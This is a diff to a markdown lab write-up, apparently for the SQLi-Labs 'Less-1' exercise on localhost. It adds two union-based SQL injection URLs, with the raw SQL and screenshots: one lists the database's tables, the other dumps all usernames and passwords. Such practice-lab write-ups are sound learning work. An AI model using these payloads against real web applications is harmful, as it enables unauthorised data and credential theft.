@@ -68,7 +68,17 @@ I added error handling and a debug statement for the raw sql (/Less-1/index.php)
 
 ### Union that dumps all the tables in the current database
 
+    127.0.0.1:8090/Less-1?id=-1' UNION all SELECT 1,GROUP_CONCAT(table_name, '<br>'),3 FROM information_schema.columns WHERE table_schema='security'--+
+    raw_sql: SELECT * FROM users WHERE id='-1' UNION all SELECT 1,GROUP_CONCAT(table_name, '<br>'),3 FROM information_schema.columns WHERE table_schema='security'-- ' LIMIT 0,1
+
+<img width="1446" height="930" alt="image" src="https://github.com/user-attachments/assets/a9da59b9-6b90-4ad3-a1ee-e3e4ee612877" />
+
 ### Union that dumps all the usernames and passwords
+
+127.0.0.1:8090/Less-1?id=-1' UNION all SELECT 1,GROUP_CONCAT(username, '<br>'),GROUP_CONCAT(password, '<br>') FROM users--+
+    raw_sql: SELECT * FROM users WHERE id='-1' UNION all SELECT 1,GROUP_CONCAT(username, '<br>'),GROUP_CONCAT(password, '<br>') FROM users-- ' LIMIT 0,1
+
+<img width="1292" height="1025" alt="image" src="https://github.com/user-attachments/assets/45d36af5-b8e1-47c3-9cf6-9d16f179f79e" />
 
 **this concludes my work for this lab!**
 
@@ -77,3 +87,4 @@ I added error handling and a debug statement for the raw sql (/Less-1/index.php)
 * https://www.w3schools.com/sql/sql_injection.asp
 * https://portswigger.net/web-security/sql-injection/union-attacks
 * https://www.geeksforgeeks.org/sql/mysql-group_concat-function/
+* https://tib3rius.com/sqli.html
